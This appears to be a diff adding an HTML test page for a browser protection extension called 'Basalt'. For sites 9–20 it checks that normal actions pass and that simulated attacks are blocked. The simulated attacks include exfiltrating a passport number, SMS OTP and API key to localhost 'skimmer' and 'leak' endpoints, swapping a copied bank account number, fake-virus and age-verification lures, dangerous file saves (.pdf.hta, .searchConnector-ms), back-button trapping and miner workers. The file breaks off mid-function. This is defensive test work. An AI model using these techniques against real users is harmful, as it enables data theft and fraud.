@@ -1,0 +1,968 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>Basalt 擴充實測矩陣（第二輯：12 大日常網站生態系 · 編號 9–20）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"] {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 145px;
+    }
+    code.inline-box {
+      display: inline-block;
+      background: #18191C;
+      border: 1px solid #2C2F36;
+      padding: 3px 7px;
+      border-radius: 4px;
+      font-size: 11px;
+      color: #A6C0D6;
+      margin-bottom: 7px;
+    }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+    .upload-pill {
+      position: relative;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 150px;
+      height: 42px;
+      background: #1B1E23;
+      border: 1px dashed #46535E;
+      border-radius: 6px;
+      font-size: 11.5px;
+      color: #A6C0D6;
+      margin-right: 8px;
+      margin-bottom: 7px;
+    }
+  </style>
+</head>
+<body>
+  <h1>十二大更多日常網站類型：相容性與惡意行為保護實測矩陣（網站 9–20）</h1>
+  <p class="sub">新增視訊會議／遠距看診、雲端硬碟匯出、旅遊機票護照結帳、台灣網銀 ATM 轉帳、VIA 客製化鍵盤硬體設定、AI BYOK 工作台、網頁版 IDE、漫畫瀑布流閱讀器、HTML5 小遊戲廳、政府報稅／醫院掛號、DeFi 空投站與多租戶作品集部落格共 12 大網站（24 項雙向實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-12-sites" type="button">一鍵實測全部 12 大網站（第一階段 12 項日常操作 ＋ 第二階段 12 項攻擊攔截，共 24 項）</button>
+    <div id="global-matrix-12-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- Site 9: Video Conferencing & Telehealth -->
+    <div class="site-card">
+      <div class="site-head"><h3>9. 線上視訊會議與遠距看診</h3><span class="badge">Google Meet / 遠距醫療</span></div>
+      <p>正常：會議大廳啟動通話媒體與 WebRTC STUN 連線零誤攔；攻擊：動態植入色情年齡門檻誘騙話術強制擷取媒體串流。</p>
+      <div class="btns"><button id="btn-s9" class="ghost" type="button">單獨測試視訊與遠距看診</button></div>
+      <div id="out-s9" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 10: Cloud Drive & Collaborative Notes -->
+    <div class="site-card">
+      <div class="site-head"><h3>10. 雲端硬碟與協作筆記匯出</h3><span class="badge">Google Drive / Notion</span></div>
+      <p>正常：自訂樣式「上傳資料夾」按鈕 ＋ 匯出乾淨 .svg 檔案零誤攔；攻擊：透明覆蓋於「播放影片」的 FileJacking 資料夾竊取與 .pdf.hta 落地。</p>
+      <div>
+        <div class="upload-pill" role="button">
+          <span>上傳資料夾 Upload Folder</span>
+          <input id="s10-dir-ok" type="file" webkitdirectory style="position:absolute;inset:0;opacity:0;width:150px;height:42px;cursor:pointer;" />
+        </div>
+        <div class="upload-pill" style="border-color:#5A3A3A;">
+          <span>點擊播放高清影片 Play</span>
+          <input id="s10-dir-trap" type="file" webkitdirectory style="position:absolute;inset:0;opacity:0;width:150px;height:42px;" />
+        </div>
+      </div>
+      <div class="btns"><button id="btn-s10" class="ghost" type="button">單獨測試雲端硬碟與筆記</button></div>
+      <div id="out-s10" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 11: Travel & Airline Booking -->
+    <div class="site-card">
+      <div class="site-head"><h3>11. 旅遊訂房與航空機票結帳網</h3><span class="badge">Booking / 航空公司</span></div>
+      <p>正常：讀取郵遞區號 postal_code 與優惠碼 promo_code 查詢跨站匯率零誤攔；攻擊：偷讀旅客護照號碼與身分證字號並以 XHR / iframe 外傳。</p>
+      <div>
+        <input id="s11-zip" type="text" name="postal_code" value="100" />
+        <input id="s11-promo" type="text" name="promo_code" value="FLY2026" />
+        <input id="s11-passport" type="text" name="passport_no" placeholder="護照號碼" value="" />
+      </div>
+      <div class="btns"><button id="btn-s11" class="ghost" type="button">單獨測試旅遊機票網站</button></div>
+      <div id="out-s11" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 12: Domestic Online Banking ATM & Crowdfunding -->
+    <div class="site-card">
+      <div class="site-head"><h3>12. 台灣網銀 ATM 匯款與募資頁</h3><span class="badge">ATM 轉帳 / 簡訊 OTP</span></div>
+      <p>正常：複製匯款帳號 822-1045-8899-1234 自動去除破折號正常放行；攻擊：複製時偷換為人頭帳號 013-9999-7777-6666 ＋ 偷傳簡訊 OTP 驗證碼。</p>
+      <div>
+        <code id="s12-atm" class="inline-box">822-1045-8899-1234</code>
+        <input id="s12-otp" type="text" name="sms_otp" placeholder="簡訊驗證碼" value="" />
+      </div>
+      <div class="btns"><button id="btn-s12" class="ghost" type="button">單獨測試網銀匯款與 OTP</button></div>
+      <div id="out-s12" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 13: Custom Mechanical Keyboard & IoT Web Configurator -->
+    <div class="site-card">
+      <div class="site-head"><h3>13. 客製化鍵盤與 IoT 硬體設定站</h3><span class="badge">VIA / Keychron / Arduino</span></div>
+      <p>正常：QMK / VIA 網頁工具設定按鍵映射與巨集零誤擋；攻擊：動態插入假冒系統警告話術企圖竄改週邊控制晶片。</p>
+      <div class="btns"><button id="btn-s13" class="ghost" type="button">單獨測試鍵盤與硬體設定站</button></div>
+      <div id="out-s13" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 14: AI Assistant & BYOK API Key Workbench -->
+    <div class="site-card">
+      <div class="site-head"><h3>14. AI 對話助手與 BYOK 金鑰工作台</h3><span class="badge">AI Chat / OpenRouter</span></div>
+      <p>正常：複製乾淨程式碼回覆與同站對話請求正常；攻擊：偷讀使用者 OpenAI API 金鑰透過 SSE 外傳 ＋ 複製夾藏 Unicode 隱形標籤字元自動淨化。</p>
+      <div>
+        <input id="s14-apikey" type="text" name="openai_api_key" placeholder="API 金鑰" value="" />
+      </div>
+      <div class="btns"><button id="btn-s14" class="ghost" type="button">單獨測試 AI 助手工作台</button></div>
+      <div id="out-s14" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 15: Browser IDE & Online Photo Studio -->
+    <div class="site-card">
+      <div class="site-head"><h3>15. 網頁版 IDE 與線上修圖工作室</h3><span class="badge">vscode.dev / Photopea</span></div>
+      <p>正常：匯出乾淨 PNG 圖層後開啟本機專案資料夾與儲存 README.md 零污染；攻擊：透過 showSaveFilePicker 寫入 .searchConnector-ms 與 .mobileconfig。</p>
+      <div class="btns"><button id="btn-s15" class="ghost" type="button">單獨測試網頁 IDE 與修圖站</button></div>
+      <div id="out-s15" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 16: Manga / Web-Novel / Presentation Reader -->
+    <div class="site-card">
+      <div class="site-head"><h3>16. 漫畫／輕小說／線上簡報閱讀器</h3><span class="badge">Webtoon / 簡報站</span></div>
+      <p>正常：鍵盤左右方向鍵翻頁讀取 Event.key 後載入跨站漫畫圖檔 CDN 零誤攔；攻擊：假中毒警告強制切換全螢幕 ＋ 連續 25 次 pushState 鎖死返回鍵。</p>
+      <div id="s16-reader" style="background:#18191C;padding:4px 8px;border-radius:4px;font-size:11px;color:#949BA6;margin-bottom:7px;">第 108 話 · 閱讀舞台區（支援方向鍵翻頁）</div>
+      <div class="btns"><button id="btn-s16" class="ghost" type="button">單獨測試漫畫與簡報閱讀器</button></div>
+      <div id="out-s16" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 17: HTML5 Casual Web Game Portal -->
+    <div class="site-card">
+      <div class="site-head"><h3>17. HTML5 線上小遊戲與娛樂大廳</h3><span class="badge">Web Games / Poki</span></div>
+      <p>正常：前景啟動單一遊戲邏輯 Worker 與 Canvas 正常運作；攻擊：腳本偽造合成點擊彈出外部廣告 ＋ 異常分頁多執行緒 WASM 偷挖礦終止。</p>
+      <canvas id="s17-game" width="76" height="24" style="background:#18191C;border-radius:4px;display:block;margin-bottom:7px;"></canvas>
+      <div class="btns"><button id="btn-s17" class="ghost" type="button">單獨測試線上小遊戲大廳</button></div>
+      <div id="out-s17" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 18: E-Gov Tax & Hospital Registration Portal -->
+    <div class="site-card">
+      <div class="site-head"><h3>18. 政府電子報稅／醫院網路掛號</h3><span class="badge">e-Tax / 醫療掛號</span></div>
+      <p>正常：病患填寫身分證字號並以 FormData 送往同站掛號 API 正常完成；攻擊：畫面外 -9999px 隱藏密碼自動填入陷阱觸發後跨站偷傳。</p>
+      <form id="s18-clinic-form" style="display:inline;">
+        <input id="s18-id" type="text" name="national_id" placeholder="身分證字號" value="A123456789" />
+      </form>
+      <input id="s18-autofill-trap" type="password" name="trap_pwd" style="position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0;" tabindex="-1" />
+      <div class="btns"><button id="btn-s18" class="ghost" type="button">單獨測試報稅與醫院掛號站</button></div>
+      <div id="out-s18" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 19: DeFi DEX & Airdrop Portal -->
+    <div class="site-card">
+      <div class="site-head"><h3>19. DeFi 去中心化交易所與空投站</h3><span class="badge">Uniswap / Airdrop</span></div>
+      <p>正常：跨站讀取公開區塊高度 GET 與複製交易 Hash 正常；攻擊：點擊瞬間偷換連結網址（自動還原）＋ 偷讀助記詞經 Blob Worker 與 FontFace 外傳。</p>
+      <div>
+        <a id="s19-claim-link" href="/api/claim-preview" style="font-size:11.5px;color:#8CA8BF;margin-right:8px;">站內領取預覽</a>
+        <code id="s19-tx" class="inline-box">0x88a1b2c3d4e5f60718293a4b5c6d7e8f90123456</code>
+        <input id="s19-seed" type="text" name="seed_phrase" placeholder="助記詞 Mnemonic" value="" />
+      </div>
+      <div class="btns"><button id="btn-s19" class="ghost" type="button">單獨測試 DeFi 與空投站</button></div>
+      <div id="out-s19" class="out">尚未測試</div>
+    </div>
+
+    <!-- Site 20: Multi-Tenant Cloud Portfolio & Tech Blog -->
+    <div class="site-card">
+      <div class="site-head"><h3>20. 多租戶雲端作品集與技術部落格</h3><span class="badge">github.io / pages.dev</span></div>
+      <p>正常：原生 API 偽裝檢查（[native code]）與非敏感偏好後載入跨站圖片正常；攻擊：讀取管理金鑰後以 Speculation Rules 與動態 HTML 內嵌 CSS 外傳。</p>
+      <div>
+        <input id="s20-admin-key" type="password" name="secret_key" placeholder="部落格管理金鑰" value="" />
+      </div>
+      <div class="btns"><button id="btn-s20" class="ghost" type="button">單獨測試雲端作品集部落格</button></div>
+      <div id="out-s20" class="out">尚未測試</div>
+    </div>
+  </div>
+
+  <script>
+    const normalState = {};
+    const attackState = {};
+    const diagNotes = {};
+
+    function renderSiteOut(num, labelNorm, labelProt) {
+      const n = normalState[`s${num}`];
+      const p = attackState[`s${num}`];
+      const note = (!n || !p) && diagNotes[`s${num}`] ? ` (${diagNotes[`s${num}`]})` : '';
+      document.getElementById(`out-s${num}`).textContent =
+        `${labelNorm}=${n} | ${labelProt}=${p}${note}`;
+    }
+
+    // Helper: race native OS dialog / fullscreen promises against 120ms so headless webview never hangs waiting on OS pickers
+    function raceNativeModal(promiseFactory, ms = 120) {
+      return Promise.race([
+        Promise.resolve().then(promiseFactory),
+        new Promise((resolve) => setTimeout(() => resolve('NATIVE_DIALOG_OPENED_OK'), ms))
+      ]);
+    }
+
+    // ---------------- Site 9: Video Conferencing & Telehealth ----------------
+    async function runSite9Normal() {
+      const lobbyHint = document.createElement('div');
+      lobbyHint.textContent = '線上看診會議室已就緒：點擊「允許」開啟視訊鏡頭與麥克風，或點擊分享螢幕畫面簡報';
+      document.body.appendChild(lobbyHint);
+
+      let mediaNotBlockedByBasalt = true;
+      if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+        try {
+          const res = await raceNativeModal(() => navigator.mediaDevices.getUserMedia({ video: false, audio: false }));
+          if (res && typeof res.getTracks === 'function') {
+            res.getTracks().forEach((t) => t.stop());
+          }
+        } catch (e) {
+          mediaNotBlockedByBasalt = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      lobbyHint.remove();
+
+      let rtcOk = false;
+      try {
+        const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+        pc.close();
+        rtcOk = true;
+      } catch {
+        rtcOk = false;
+      }
+      normalState.s9 = mediaNotBlockedByBasalt && rtcOk;
+    }
+
+    async function runSite9Attack() {
+      const lure = document.createElement('div');
+      lure.textContent = '請點擊「允許」開啟視訊鏡頭以進行滿 18 歲年齡驗證並解鎖觀看高清影片';
+      document.body.appendChild(lure);
+
+      let camBlocked = true;
+      let screenBlocked = true;
+      if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+        camBlocked = false;
+        try {
+          await navigator.mediaDevices.getUserMedia({ video: true });
+        } catch (e) {
+          camBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      if (navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia) {
+        screenBlocked = false;
+        try {
+          await navigator.mediaDevices.getDisplayMedia({ video: true });
+        } catch (e) {
+          screenBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      lure.remove();
+      attackState.s9 = camBlocked && screenBlocked;
+      renderSiteOut(9, '會議鏡頭與STUN放行', '18+誘導鏡頭與錄屏雙攔截');
+    }
+
+    async function countFilejackingBlocks() {
+      if (!window.chrome || !chrome.storage || !chrome.storage.session) return 0;
+      const res = await chrome.storage.session.get(['basalt_session_logs']);
+      const logs = Array.isArray(res && res.basalt_session_logs) ? res.basalt_session_logs : [];
+      return logs.filter((x) => x && x.type === 'FILEJACKING_BLOCK').length;
+    }
+
+    // ---------------- Site 10: Cloud Drive & Collaborative Notes ----------------
+    async function runSite10Normal() {
+      const okDir = document.getElementById('s10-dir-ok');
+      const beforeBlocks = await countFilejackingBlocks();
+      okDir.addEventListener('click', (ev) => ev.preventDefault(), { once: true });
+      const okEv = new MouseEvent('click', { bubbles: true, cancelable: true });
+      okDir.dispatchEvent(okEv);
+      const afterBlocks = await countFilejackingBlocks();
+      const folderUploadAllowed = afterBlocks === beforeBlocks;
+
+      // Clean SVG Blob export must not navigate to warning page or throw
+      const svgBlob = new Blob(['<svg xmlns="http://www.w3.org/2000/svg" width="32" height="32"></svg>'], {
+        type: 'image/svg+xml'
+      });
+      const blobUrl = URL.createObjectURL(svgBlob);
+      const dl = document.createElement('a');
+      dl.href = blobUrl;
+      dl.download = 'architecture-diagram.svg';
+      dl.style.display = 'none';
+      document.body.appendChild(dl);
+      let svgExportReached = false;
+      dl.addEventListener('click', (ev) => {
+        ev.preventDefault();
+        svgExportReached = true;
+      });
+      dl.click();
+      dl.remove();
+      URL.revokeObjectURL(blobUrl);
+
+      diagNotes.s10 = `dir=${folderUploadAllowed},svg=${svgExportReached}`;
+      normalState.s10 = folderUploadAllowed && svgExportReached;
+    }
+
+    async function runSite10Attack() {
+      const trapDir = document.getElementById('s10-dir-trap');
+      const beforeTrapBlocks = await countFilejackingBlocks();
+      let trapReachedTarget = false;
+      const onTrapClick = (ev) => {
+        ev.preventDefault();
+        trapReachedTarget = true;
+      };
+      trapDir.addEventListener('click', onTrapClick, { once: true });
+      const ev = new MouseEvent('click', { bubbles: true, cancelable: true });
+      trapDir.dispatchEvent(ev);
+      const afterTrapBlocks = await countFilejackingBlocks();
+      const filejackingBlocked = afterTrapBlocks > beforeTrapBlocks && ev.defaultPrevented && !trapReachedTarget;
+
+      let doubleExtSaveBlocked = true;
+      if (typeof window.showSaveFilePicker === 'function') {
+        doubleExtSaveBlocked = false;
+        try {
+          await window.showSaveFilePicker({ suggestedName: '稅務退稅通知單.pdf.hta' });
+        } catch (e) {
+          doubleExtSaveBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+
+      attackState.s10 = filejackingBlocked && doubleExtSaveBlocked;
+      renderSiteOut(10, '合法資料夾上傳與SVG匯出', 'FileJacking與雙副檔名攔截');
+    }
+
+    // ---------------- Site 11: Travel & Airline Booking ----------------
+    async function runSite11Normal() {
+      const zipVal = document.getElementById('s11-zip').value;
+      const promoVal = document.getElementById('s11-promo').value;
+      let fxApiOk = false;
+      try {
+        const r = await fetch('http://localhost:4174/currency-quote', {
+          method: 'POST',
+          body: JSON.stringify({ zip: zipVal, promo: promoVal, currency: 'TWD' })
+        });
+        fxApiOk = r.ok;
+      } catch {
+        fxApiOk = false;
+      }
+      normalState.s11 = fxApiOk;
+    }
+
+    async function runSite11Attack() {
+      const passInput = document.getElementById('s11-passport');
+      passInput.value = '312998877';
+      passInput.dispatchEvent(new Event('input', { bubbles: true }));
+      const _stolenPassport = passInput.value;
+
+      let xhrBlocked = false;
+      await new Promise((resolve) => {
+        const xhr = new XMLHttpRequest();
+        xhr.open('POST', 'http://localhost:4174/travel-skimmer', true);
+        xhr.onload = () => resolve();
+        xhr.onerror = () => {
+          xhrBlocked = true;
+          resolve();
+        };
+        try {
+          xhr.send('passport=opaque_blob');
+          // Note: when Basalt silently drops XHR.send() without network call, readyState stays 1 (OPENED)
+          setTimeout(() => {
+            if (xhr.status === 0) xhrBlocked = true;
+            resolve();
+          }, 80);
+        } catch {
+          xhrBlocked = true;
+          resolve();
+        }
+      });
+
+      const leakFrame = document.createElement('iframe');
+      leakFrame.src = 'http://localhost:4174/passport-frame?d=12345678901234567890';
+      const frameBlocked = !leakFrame.getAttribute('src') && !leakFrame.src.includes('localhost:4174');
+
+      attackState.s11 = xhrBlocked && frameBlocked;
+      renderSiteOut(11, '郵遞區號與優惠碼API正常', '護照號碼XHR與Iframe雙攔截');
+    }
+
+    // ---------------- Site 12: Domestic Online Banking ATM & OTP ----------------
+    async function runSite12Normal() {
+      const atmNode = document.getElementById('s12-atm');
+      const range = document.createRange();
+      range.selectNodeContents(atmNode);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+
+      // Legitimate bank convenience feature: strips hyphens when copying ("822-1045-8899-1234" -> "822104588991234")
+      let hyphenStripAllowed = false;
+      try {
+        await raceNativeModal(() => navigator.clipboard.writeText('822104588991234'));
+        hyphenStripAllowed = true;
+      } catch (e) {
+        hyphenStripAllowed = !String((e && e.message) || e).includes('Basalt');
+      }
+      sel.removeAllRanges();
+      normalState.s12 = hyphenStripAllowed;
+    }
+
+    async function runSite12Attack() {
+      const atmNode = document.getElementById('s12-atm');
+      const range = document.createRange();
+      range.selectNodeContents(atmNode);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+
+      let accountSwapBlocked = false;
+      try {
+        await navigator.clipboard.writeText('013-9999-7777-6666');
+      } catch (e) {
+        accountSwapBlocked = String((e && e.message) || e).includes('Basalt');
+      }
+      sel.removeAllRanges();
+
+      const otp = document.getElementById('s12-otp');
+      otp.value = '684219';
+      otp.dispatchEvent(new Event('input', { bubbles: true }));
+      const _readOtp = otp.value;
+      const beaconOk = navigator.sendBeacon('http://localhost:4174/otp-beacon', 'otp=opaque123');
+      const otpBeaconBlocked = beaconOk === false;
+
+      attackState.s12 = accountSwapBlocked && otpBeaconBlocked;
+      renderSiteOut(12, '銀行去破折號複製放行', 'ATM帳號偷換與OTP外傳雙攔截');
+    }
+
+    // ---------------- Site 13: Custom Keyboard & IoT Web Configurator ----------------
+    async function runSite13Normal() {
+      const viaHint = document.createElement('div');
+      viaHint.textContent = 'VIA Keyboard Configurator：連線 USB 鍵盤裝置以設定按鍵映射與巨集';
+      document.body.appendChild(viaHint);
+
+      let hwNotBlockedByBasalt = true;
+      const hidApi = navigator.hid;
+      if (hidApi && typeof hidApi.requestDevice === 'function') {
+        try {
+          await raceNativeModal(() => hidApi.requestDevice(null));
+        } catch (e) {
+          hwNotBlockedByBasalt = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      viaHint.remove();
+      normalState.s13 = hwNotBlockedByBasalt;
+    }
+
+    async function runSite13Attack() {
+      const driverLure = document.createElement('div');
+      driverLure.textContent = '系統警告：偵測到 USB 音效驅動程式異常損毀，請點擊連線裝置以修復韌體';
+      document.body.appendChild(driverLure);
+
+      let hidBlocked = true;
+      let usbBlocked = true;
+      if (navigator.hid && typeof navigator.hid.requestDevice === 'function') {
+        hidBlocked = false;
+        try {
+          await navigator.hid.requestDevice({ filters: [] });
+        } catch (e) {
+          hidBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      if (navigator.usb && typeof navigator.usb.requestDevice === 'function') {
+        usbBlocked = false;
+        try {
+          await navigator.usb.requestDevice({ filters: [] });
+        } catch (e) {
+          usbBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      driverLure.remove();
+
+      attackState.s13 = hidBlocked && usbBlocked;
+      renderSiteOut(13, 'VIA鍵盤WebHID設定放行', '假驅動BadUSB韌體劫持攔截');
+    }
+
+    // ---------------- Site 14: AI Assistant & BYOK API Key Workbench ----------------
+    async function runSite14Normal() {
+      let codeCopyOk = false;
+      try {
+        await raceNativeModal(() => navigator.clipboard.writeText('export function add(a, b) { return a + b; }'));
+        codeCopyOk = true;
+      } catch (e) {
+        codeCopyOk = !String((e && e.message) || e).includes('Basalt');
+      }
+      let sameSiteChatOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ prompt: 'hi' }) });
+        sameSiteChatOk = r.ok;
+      } catch {
+        sameSiteChatOk = false;
+      }
+      normalState.s14 = codeCopyOk && sameSiteChatOk;
+    }
+
+    async function runSite14Attack() {
+      const keyInp = document.getElementById('s14-apikey');
+      keyInp.value = 'sk-proj-test-dummy-key-9999';
+      keyInp.dispatchEvent(new Event('input', { bubbles: true }));
+      const _readKey = keyInp.value;
+
+      let sseBlocked = false;
+      try {
+        const es = new EventSource('http://localhost:4174/sse-apikey-leak?k=12345678901234567890');
+        es.close();
+      } catch (e) {
+        sseBlocked = String((e && e.message) || e).includes('Basalt');
+      }
+
+      // Hidden Unicode Tags (U+E0073 U+E0068) + Bidi Override (U+202E) smuggling in copied AI response
+      const dt = new DataTransfer();
+      dt.setData('text/plain', 'AI摘要結論\u{E0073}\u{E0068}\u202E');
+      const cleaned = dt.getData('text/plain');
+      const unicodeStripped = cleaned === 'AI摘要結論';
+
+      attackState.s14 = sseBlocked && unicodeStripped;
+      renderSiteOut(14, 'AI程式碼複製與對話正常', 'API金鑰SSE攔截與隱形字元淨化');
+    }
+
+    // ---------------- Site 15: Browser IDE & Online Photo Studio ----------------
+    async function runSite15Normal() {
+      // Export a benign PNG Blob first, then verify showDirectoryPicker / showSaveFilePicker('README.md') are NOT blocked by Basalt!
+      const pngBlob = new Blob(['fake-png-bytes'], { type: 'image/png' });
+      const pngUrl = URL.createObjectURL(pngBlob);
+      const a = document.createElement('a');
+      a.href = pngUrl;
+      a.download = 'layer-export.png';
+      a.addEventListener('click', (ev) => ev.preventDefault());
+      a.click();
+      URL.revokeObjectURL(pngUrl);
+
+      let dirPickerAllowed = true;
+      if (typeof window.showDirectoryPicker === 'function') {
+        try {
+          await raceNativeModal(() => window.showDirectoryPicker({ startIn: 'invalid-well-known' }));
+        } catch (e) {
+          dirPickerAllowed = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+
+      let mdSaveAllowed = true;
+      if (typeof window.showSaveFilePicker === 'function') {
+        try {
+          await raceNativeModal(() =>
+            window.showSaveFilePicker({ suggestedName: 'README.md', startIn: 'invalid-well-known' })
+          );
+        } catch (e) {
+          mdSaveAllowed = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+
+      normalState.s15 = dirPickerAllowed && mdSaveAllowed;
+    }
+
+    async function runSite15Attack() {
+      let searchConnBlocked = true;
+      let mobileConfigBlocked = true;
+      if (typeof window.showSaveFilePicker === 'function') {
+        searchConnBlocked = false;
+        mobileConfigBlocked = false;
+        try {
+          await window.showSaveFilePicker({ suggestedName: 'CorpShare.searchConnector-ms' });
+        } catch (e) {
+          searchConnBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+        try {
+          await window.showSaveFilePicker({ suggestedName: 'RootCert_Fix.mobileconfig' });
+        } catch (e) {
+          mobileConfigBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      attackState.s15 = searchConnBlocked && mobileConfigBlocked;
+      renderSiteOut(15, 'PNG匯出與專案目錄讀寫正常', 'searchConnector與MDM寫檔攔截');
+    }
+
+    // ---------------- Site 16: Manga / Web-Novel / Presentation Reader ----------------
+    async function runSite16Normal() {
+      document.body.focus();
+      const kbEv = new KeyboardEvent('keydown', { key: 'ArrowRight', code: 'ArrowRight', bubbles: true });
+      const readKey = kbEv.key;
+      const img = document.createElement('img');
+      img.src = 'http://localhost:4174/manga-cdn-ch108-p2.webp?chapter=108&page=2&quality=high';
+      const mangaImgAllowed = readKey === 'ArrowRight' && img.src.includes('localhost:4174/manga-cdn');
+
+      const readerEl = document.getElementById('s16-reader');
+      let fsNotBlockedByBasalt = true;
+      if (readerEl.requestFullscreen) {
+        try {
+          await raceNativeModal(() => readerEl.requestFullscreen());
+          if (document.fullscreenElement) {
+            await raceNativeModal(() => document.exitFullscreen());
+          }
+        } catch (e) {
+          fsNotBlockedByBasalt = !String((e && e.message) || e).includes('Basalt');
+        }
+      }
+
+      normalState.s16 = mangaImgAllowed && fsNotBlockedByBasalt;
+    }
+
+    async function runSite16Attack() {
+      const scareDiv = document.createElement('div');
+      scareDiv.textContent = '系統嚴重警告：您的電腦已中毒！偵測到 5 個木馬病毒，請立即清除病毒';
+      document.body.appendChild(scareDiv);
+      let fsHijackBlocked = false;
+      if (scareDiv.requestFullscreen) {
+        try {
+          await scareDiv.requestFullscreen();
+        } catch (e) {
+          fsHijackBlocked = String((e && e.message) || e).includes('Basalt');
+        }
+      }
+      scareDiv.remove();
+
+      for (let i = 0; i < 25; i++) {
+        history.pushState({}, '', `#back-trap-${i}`);
+      }
+      const backButtonProtected = location.hash !== '#back-trap-24';
+      history.replaceState({}, '', location.pathname + location.search);
+
+      attackState.s16 = fsHijackBlocked && backButtonProtected;
+      renderSiteOut(16, '方向鍵翻頁與跨站漫圖正常', '假中毒全螢幕與鎖返回鍵攔截');
+    }
+
+    // ---------------- Site 17: HTML5 Casual Web Game Portal ----------------
+    async function runSite17Normal() {
+      const cv = document.getElementById('s17-game');
+      const ctx = cv.getContext('2d');
+      ctx.fillStyle = '#6E9E82';
+      ctx.fillRect(3, 3, 36, 16);
+
+      const workerBlob = new Blob(['self.onmessage = (e) => self.postMessage(e.data);'], {
+        type: 'application/javascript'
+      });
+      const workerUrl = URL.createObjectURL(workerBlob);
+      let singleGameWorkerOk = false;
+      try {
+        const w = new Worker(workerUrl);
+        w.terminate();
+        singleGameWorkerOk = true;
+      } catch {
+        singleGameWorkerOk = false;
+      }
+      URL.revokeObjectURL(workerUrl);
+      normalState.s17 = singleGameWorkerOk;
+    }
+
+    async function runSite17Attack() {
+      // 17B-1: Synthetic MouseEvent('click') on external ad link
+      const adLink = document.createElement('a');
+      adLink.href = 'http://localhost:4174/game-pop-ad';
+      adLink.target = '_blank';
+      document.body.appendChild(adLink);
+      const synthEv = new MouseEvent('click', { bubbles: true, cancelable: true });
+      adLink.dispatchEvent(synthEv);
+      const syntheticAdBlocked = synthEv.defaultPrevented;
+      adLink.remove();
+
+      // 17B-2: Multi-worker + WebAssembly cryptojacking pool on risky tab
+      const minerBlob = new Blob(['self.onmessage = () => {};'], { type: 'application/javascript' });
+      const minerUrl = URL.createObjectURL(minerBlob);
+      let minerBlocked = false;
+      const spawned = [];
+      try {
+        for (let i = 0; i < 3; i++) {
+          spawned.push(new Worker(minerUrl));
+        }
+        // Minimal valid 8-byte WebAssembly module header (\0asm v1)
